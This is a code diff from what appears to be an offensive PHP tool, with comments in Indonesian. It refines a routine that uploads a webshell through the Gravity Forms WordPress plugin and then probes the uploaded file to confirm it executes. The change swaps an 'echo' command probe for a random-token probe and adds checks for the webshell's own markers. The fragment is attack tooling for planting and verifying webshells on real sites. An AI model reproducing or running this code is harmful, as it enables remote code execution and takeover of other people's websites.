@@ -400,14 +400,16 @@ function try_gravityforms(Http $h, $shellName, array $opts, $uploadsUrl, $knownP
                 $cands = gf_landing_urls($uploadsUrl, $c, $baseName, $ext);
             }
             foreach ($cands as $cu) {
-                // satu request: ?bbhx=echo BBHX_OK -> 200+BBHX_OK = eksekusi; 200 tanpa penanda = mendarat statis
-                $rv = $h->request($cu . (has($cu, '?') ? '&' : '?') . 'bbhx=' . urlencode('echo BBHX_OK'));
-                if ($rv['code'] === 200 && has($rv['body'], 'BBHX_OK')) {
+                // satu request aksi php + token acak (token gak ada di URL): 200+token = eksekusi;
+                // 200 + source shell (polyglot/php mentah) = mendarat statis; 200 lain (404 page) = bukan apa-apa
+                $p = verify_shell_probe($h, $cu);
+                $rv = $h->request($p['url']);
+                if ($rv['code'] === 200 && has($rv['body'], $p['token'])) {
                     ok('gravityforms: shell ' . $name . ' ke-upload DAN dieksekusi -> ' . $cu);
                     record('gravityforms', ['form' => $c['form_id'], 'mode' => $c['settings'] ? 'async' : 'sync', 'name' => $name, 'shell' => $cu]);
                     return $cu;
                 }
-                if ($rv['code'] === 200) { $landed[] = $cu; break; }
+                if ($rv['code'] === 200 && (has($rv['body'], 'bbhx webshell') || has($rv['body'], 'BBHX_KEY'))) { $landed[] = $cu; break; }
             }
             if ($landed !== []) break; // udah ada yang mendarat (statis) — rung berikutnya satu keluarga, sama aja
         }
